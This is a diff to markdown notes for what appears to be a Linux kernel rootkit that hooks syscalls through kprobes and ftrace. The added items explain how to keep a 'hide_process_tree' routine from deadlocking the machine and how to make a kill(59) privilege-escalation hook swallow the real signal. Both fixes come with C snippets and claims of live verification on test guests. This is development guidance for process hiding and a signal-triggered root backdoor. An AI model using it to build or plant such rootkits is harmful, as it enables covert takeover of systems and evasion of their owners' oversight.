@@ -139,6 +139,24 @@ static DEFINE_PER_CPU(int, kp_stat_active);
 #endif
 ```
 
+5. **`read_trylock` instead of `read_lock` on sleeping/long-held rwlocks** — the pre_handler runs in INT3 with `IF=0` (IRQs disabled). Calling `read_lock(rwlock_t *)` is legal only if the writer side never needs an IPI from this CPU while holding the lock. `tasklist_lock` write-holders (fork, exit, exec) regularly issue TLB-shootdown/smp_call_function IPIs during their critical section. With IF=0, this CPU can never ACK the IPI → cross-CPU deadlock: no Oops, no serial output, entire guest freezes. **Live-verified on 3.10/4.4 (TCG 2-vCPU): kill-59 triggered hide_process_tree → read_lock(tasklist) → guest frozen 3/3 runs.** Fix: use `read_trylock`; on failure, skip the best-effort walk.
+```c
+#if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
+    /* INT3: IF=0 — blocking read_lock can IPI-deadlock cross-CPU. */
+    if (sd_tasklist_lock && !read_trylock(sd_tasklist_lock))
+        return;   /* best-effort: caller's pid already hidden above */
+    // ... walk ...
+    if (sd_tasklist_lock) read_unlock(sd_tasklist_lock);
+#else
+    /* ftrace: IRQs on — blocking read_lock is safe. */
+    if (sd_tasklist_lock) read_lock(sd_tasklist_lock);
+    // ... walk ...
+    if (sd_tasklist_lock) read_unlock(sd_tasklist_lock);
+#endif
+```
+
+6. **`NCH_HIDE_ZERO` to suppress the original, NOT `return 0`** for ACTION hooks that must prevent signal delivery — `return 0` from a kprobe pre_handler means *run the original instruction*. For a kill(59) privesc hook this delivers the real SIGRTMIN+25 (default: terminate) to the calling process mid-flight. Use `NCH_HIDE_ZERO` → trampoline redirects `regs->ip` to `nch_skip_zero`, original skipped, syscall returns 0. The ≥4.17 ftrace contract achieves the same by simply not calling `orig_kill`. **Live-verified: returning 0 from hook_kill_kp produced empty `FAIL: privesc:` on every 3.10/4.4 C9 run; NCH_HIDE_ZERO fixed it.**
+
 ## References
 - Kernel source: `arch/x86/kernel/kprobes/core.c` kprobe_handler() / kprobe_int3_handler()
 - Kernel source: `arch/x86/kernel/kprobes/opt.c` optimized_callback() — proves OPTPROBES ignores return value
